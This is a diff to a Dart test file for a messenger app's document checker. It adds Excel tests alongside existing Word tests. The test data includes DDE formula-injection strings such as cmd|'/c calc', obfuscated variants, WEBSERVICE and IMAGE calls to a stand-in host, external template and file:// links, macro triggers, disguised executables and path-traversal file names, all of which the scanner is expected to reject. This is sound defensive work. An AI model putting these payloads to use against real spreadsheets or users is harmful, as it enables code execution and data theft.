@@ -6,6 +6,7 @@ import 'dart:typed_data';
 
 import 'package:flutter_test/flutter_test.dart';
 import 'package:fuchsbau_messenger/dokument.dart';
+import 'package:fuchsbau_messenger/packen.dart';
 
 Uint8List bytes(String text) => latin1.encode(text);
 
@@ -34,17 +35,6 @@ String strom(
   return '9 0 obj << $typ /N ${objekte.length} /First ${kopf.length} $zusatz '
       '/Length ${laenge ?? daten.length} >> stream\n'
       '${latin1.decode(daten)}\nendstream endobj';
-}
-
-int crc32(List<int> b) {
-  var c = 0xFFFFFFFF;
-  for (final z in b) {
-    c ^= z;
-    for (var k = 0; k < 8; k++) {
-      c = c.isOdd ? 0xEDB88320 ^ (c >> 1) : c >> 1;
-    }
-  }
-  return c ^ 0xFFFFFFFF;
 }
 
 typedef Eintrag = ({String name, List<int> inhalt});
@@ -128,6 +118,37 @@ Uint8List word(
   Map<String, List<int>> dazu = const {},
 }) =>
     zip(wordTeile(text, inhaltsarten: inhaltsarten, verweise: verweise, dazu: dazu));
+
+/// Eine Excel-Datei mit einem Tabellenblatt.
+Uint8List excel(
+  String zellen, {
+  String mappe = '',
+  String verweise = '',
+  Map<String, List<int>> dazu = const {},
+}) =>
+    zip([
+      (
+        name: '[Content_Types].xml',
+        inhalt: utf8.encode('<Types><Override PartName="/xl/workbook.xml" ContentType="'
+            'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml"/>'
+            '</Types>'),
+      ),
+      (name: 'xl/workbook.xml', inhalt: utf8.encode('<workbook>$mappe</workbook>')),
+      (
+        name: 'xl/worksheets/sheet1.xml',
+        inhalt: utf8.encode('<worksheet><sheetData>$zellen</sheetData></worksheet>'),
+      ),
+      (
+        name: 'xl/worksheets/_rels/sheet1.xml.rels',
+        inhalt: utf8.encode('<Relationships>$verweise</Relationships>'),
+      ),
+      for (final MapEntry(:key, :value) in dazu.entries) (name: key, inhalt: value),
+    ]);
+
+/// Excels gemerkte Drucker-Einstellungen: vorne ein Name, dann die Längen.
+Uint8List drucker({int dahinter = 0}) => Uint8List(220 + 100 + dahinter)
+  ..[68] = 220
+  ..[70] = 100;
 
 String verweis(String art, String ziel, {String modus = ' TargetMode="External"'}) =>
     '<Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument'
@@ -248,12 +269,15 @@ void main() {
       nein('Makro', word('', dazu: {'word/vbaProject.bin': [1]}), 'andere Datei');
       nein('OLE', word('', dazu: {'word/embeddings/a.xlsx': [1]}), 'andere Datei');
       nein('Vektorgrafik', word('', dazu: {'word/media/a.emf': [1]}), 'Vektorgrafik');
-      nein('kein Bild', word('', dazu: {'word/media/a.png': utf8.encode('MZ...')}), 'als Bild ausgibt');
+      nein('kein Bild', word('', dazu: {'word/media/a.png': utf8.encode('MZ...')}), 'etwas anderes ausgibt');
       nein('docm', word('', inhaltsarten: arten.replaceAll(
         'vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml',
         'vnd.ms-word.document.macroEnabled.main+xml',
       )), 'Makros');
-      nein('Excel', word('', inhaltsarten: '<Types/>'), 'gewöhnliche Word-Datei');
+      nein('nichts', word('', inhaltsarten: '<Types/>'), 'gewöhnliche Datei');
+      // Vorne harmlos, aber im Kommentar. In Wirklichkeit steht da „macroEnabled“.
+      nein('getarnt', word('', inhaltsarten: '<Types><!-- $arten --><Override '
+          'ContentType="vnd.ms-word.document.macro&#69;nabled.main+xml"/></Types>'), 'Makros');
       for (final (art, grund) in [
         ('vbaProject', 'Makros'),
         ('oleObject', 'Objekt'),
@@ -268,15 +292,15 @@ void main() {
 
     test('Heimlich nachladen', () {
       nein('Vorlage', word('', verweise: verweis('attachedTemplate', 'https://boese/x.dotm')), 'Vorlage');
-      nein('Bild', word('', verweise: verweis('image', 'https://boese/x.png')), 'nachlädt');
-      nein('Modus klein', word('', verweise: verweis('image', 'x', modus: ' TargetMode="external"')), 'nachlädt');
-      nein('Modus kodiert', word('', verweise: verweis('image', 'x', modus: ' TargetMode="Ext&#101;rnal"')), 'nachlädt');
+      nein('Bild', word('', verweise: verweis('image', 'https://boese/x.png')), 'nachgeladen');
+      nein('Modus klein', word('', verweise: verweis('image', 'x', modus: ' TargetMode="external"')), 'nachgeladen');
+      nein('Modus kodiert', word('', verweise: verweis('image', 'x', modus: ' TargetMode="Ext&#101;rnal"')), 'nachgeladen');
       nein('doppelte Angabe', word('', verweise:
           '<Relationship Type="a/attachedTemplate" x:Type="a/hyperlink" Target="https://b" TargetMode="External"/>'), 'nicht prüfen');
       nein('Link auf Datei', word('', verweise: verweis('hyperlink', 'file:///C:/x.exe')), 'Link');
       nein('Link auf Freigabe', word('', verweise: verweis('hyperlink', r'\\boese\x')), 'Link');
-      nein('VML-Bild', word('<v:imagedata src="https://boese/x.png"/>'), 'nachlädt');
-      nein('VML-Freigabe', word("<v:imagedata src='//boese/x.png'/>"), 'nachlädt');
+      nein('VML-Bild', word('<v:imagedata src="https://boese/x.png"/>'), 'nachgeladen');
+      nein('VML-Freigabe', word("<v:imagedata src='//boese/x.png'/>"), 'nachgeladen');
     });
 
     test('Feldbefehle, auch in Stücken', () {
@@ -340,6 +364,72 @@ void main() {
     });
   });
 
+  group('Excel', () {
+    test('Harmlose kommen durch', () {
+      for (final name in ['excel.xlsx', 'libreoffice.xlsx']) {
+        ok(name, File('test/daten/$name').readAsBytesSync(), Dokumentart.xlsx);
+      }
+      ok('Formeln', excel(
+        '<f>SUM(A1:A9)</f><f>IF(A1&gt;3,"cmd|x","WEBSERVICE(")</f>'
+        '<f>Tabelle1[Summe]*2</f><f>HYPERLINK("https://a.de","Link")</f>'
+        '<f>HYPERLINK("#Blatt2!A1")</f><v>DDE|x</v>',
+        mappe: '<definedName name="Steuer">0.19</definedName>',
+        dazu: {'xl/printerSettings/printerSettings1.bin': drucker()},
+      ), Dokumentart.xlsx);
+    });
+
+    test('Formeln, die Programme starten oder etwas nachladen', () {
+      for (final f in [
+        "cmd|'/c calc'!A0",
+        "'&quot;'!A1+cmd|'/c calc'!A0&amp;&quot;&quot;",
+        '&#99;md&#124;x!A0',
+        'c<!-- -->md|x!A0',
+        'WEBSERVICE("https://boese/"&amp;A1)',
+        '_xlfn.WEBSERVICE (A1)',
+        '_xlfn.IMAGE("https://boese/x.png")',
+        'RTD("x",,"y")',
+        'CALL("urlmon","x")',
+        'REGISTER.ID("x","y")',
+        'EXEC("calc")',
+        'HYPERLINK("file:///C:/x.exe")',
+        'hyperlink("C:"&amp;"/x.exe")',
+        'HYPERLINK(A1,"Klick")',
+      ]) {
+        nein(f, excel('<c><f>$f</f></c>'), 'gesperrt');
+        nein(f, excel('<conditionalFormatting><formula>$f</formula></conditionalFormatting>'), 'gesperrt');
+        nein(f, excel('', mappe: '<definedName name="a">$f</definedName>'), 'gesperrt');
+      }
+      nein('Auto_Open', excel('', mappe: '<definedName name="_xlnm.Auto_Open">1</definedName>'), 'Makros');
+    });
+
+    test('Makros, Verbindungen und Anhängsel', () {
+      nein('Makro', excel('', dazu: {'xl/vbaProject.bin': [1]}), 'andere Datei');
+      nein('eingebettet', excel('', dazu: {'xl/embeddings/a.docx': [1]}), 'andere Datei');
+      nein('kein Drucker', excel('', dazu: {
+        'xl/printerSettings/printerSettings1.bin': utf8.encode('MZ${'x' * 300}'),
+      }), 'etwas anderes ausgibt');
+      nein('hinter dem Drucker', excel('', dazu: {
+        'xl/printerSettings/printerSettings1.bin': drucker(dahinter: 8),
+      }), 'etwas anderes ausgibt');
+      nein('Drucker woanders', excel('', dazu: {'xl/x.bin': drucker()}), 'andere Datei');
+      for (final (art, grund) in [
+        ('externalLink', 'andere Excel-Datei'),
+        ('connections', 'Datenquelle'),
+        ('queryTable', 'Datenquelle'),
+        ('oleObject', 'Objekt'),
+      ]) {
+        nein(art, excel('', verweise: verweis(art, 'x.xml', modus: '')), grund);
+      }
+      nein('Knopf', excel('<xdr:sp macro="[0]!Start"/>'), 'Makros');
+      nein('Knopf alt', excel('', dazu: {
+        'xl/drawings/v.vml': utf8.encode('<x:ClientData><x:FmlaMacro>Start</x:FmlaMacro></x:ClientData>'),
+      }), 'Makros');
+      nein('DDE', excel('<ddeLink ddeService="cmd"/>'), 'anderen Programm');
+      nein('Link', excel('', verweise: verweis('hyperlink', 'file:///C:/x.exe')), 'Link');
+      nein('VML in Word', word('', dazu: {'word/a.vml': utf8.encode('<x/>')}), 'andere Datei');
+    });
+  });
+
   test('Anderes geht nicht', () {
     for (final b in [
       Uint8List(0),
@@ -356,7 +446,7 @@ void main() {
 
   test('Zufällig Kaputtes bringt nichts zum Absturz', () {
     final wuerfel = Random(7);
-    for (final name in ['latex.pdf', 'word.docx', 'libreoffice.docx']) {
+    for (final name in ['latex.pdf', 'word.docx', 'libreoffice.docx', 'excel.xlsx']) {
       final gut = File('test/daten/$name').readAsBytesSync();
       for (var i = 0; i < 300; i++) {
         final b = Uint8List.fromList(gut);
@@ -384,6 +474,7 @@ void main() {
 
     expect(n('Rechnung März.pdf'), 'Rechnung März.pdf');
     expect(n('Brief.PDF', Dokumentart.docx), 'Brief.docx');
+    expect(n('Kosten.xlsx', Dokumentart.xlsx), 'Kosten.xlsx');
     expect(n('spiel.exe'), 'spiel.exe.pdf');
     expect(n('Rechnung\u202Efdp.exe'), 'Rechnungfdp.exe.pdf');
     expect(n('../../etc/passwd'), 'passwd.pdf');
